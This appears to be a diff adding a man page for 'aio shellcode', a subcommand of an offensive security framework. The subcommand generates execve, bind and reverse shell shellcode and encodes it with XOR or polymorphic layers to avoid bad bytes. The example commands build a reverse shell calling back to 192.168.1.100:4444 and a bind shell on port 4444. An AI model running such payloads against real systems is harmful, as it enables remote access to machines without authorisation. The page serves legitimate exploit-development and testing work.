@@ -1,0 +1,58 @@
+.\" Manpage for aio shellcode
+.TH AIO-SHELLCODE 1 "2026-12-02" "AIO Framework 1.0.0" "User Commands"
+.SH NAME
+aio shellcode \- Encode, decode, generate shellcode
+.SH SYNOPSIS
+.B aio shellcode
+[\fIoptions\fR]
+.SH OPTIONS
+.SS Generate
+.TP
+.B --generate --template \fITYPE\fR --arch \fIARCH\fR [--port \fIN\fR] [--ip \fIIP\fR] [--cmd \fICMD\fR] -o \fIFILE\fR
+.TP
+Type: execve, bind, reverse
+.TP
+Arch: x86_64, aarch64
+.SS Encode
+.TP
+.B --encode --encoder \fITYPE\fR --key \fIKEY\fR --bad-bytes \fIBYTES\fR -i \fIINPUT\fR -o \fIOUTPUT\fR
+.TP
+Encoder: xor, add, rol, ror, poly
+.TP
+Key: 0x42 or 66 (0 = auto-find)
+.TP
+Bad bytes: comma-separated hex (default: 00,0a,0d)
+.SS Decode
+.TP
+.B --decode --encoder \fITYPE\fR --key \fIKEY\fR -i \fIINPUT\fR -o \fIOUTPUT\fR
+.SS Polymorphic (4 layers)
+.TP
+.B --polymorphic --bad-bytes \fIBYTES\fR -i \fIINPUT\fR -o \fIOUTPUT\fR
+.SS Decoder Stub
+.TP
+.B --decoder-stub --arch \fIARCH\fR --encoder \fITYPE\fR --key \fIKEY\fR -o \fIFILE\fR
+.SS Find Key
+.TP
+.B --find-key --encoder \fITYPE\fR --bad-bytes \fIBYTES\fR -i \fIINPUT\fR
+.TP
+.B -h, --help
+Show help
+.SH EXAMPLES
+.TP
+Generate execve shellcode
+.B aio shellcode --generate --template execve --arch x86_64 -o sc.bin
+.TP
+Generate bind shell
+.B aio shellcode --generate --template bind --arch x86_64 --port 4444 -o bind.bin
+.TP
+Generate reverse shell
+.B aio shellcode --generate --template reverse --arch x86_64 --ip 192.168.1.100 --port 4444 -o rev.bin
+.TP
+XOR encode with auto key
+.B aio shellcode --encode --encoder xor --key 0 --bad-bytes 00,0a,0d -i sc.bin -o enc.bin
+.TP
+Polymorphic encode
+.B aio shellcode --polymorphic --bad-bytes 00,0a,0d -i sc.bin -o poly.bin
+.TP
+Generate XOR decoder stub
+.B aio shellcode --decoder-stub --arch x86_64 --encoder xor --key 0x42 -o decoder.bin
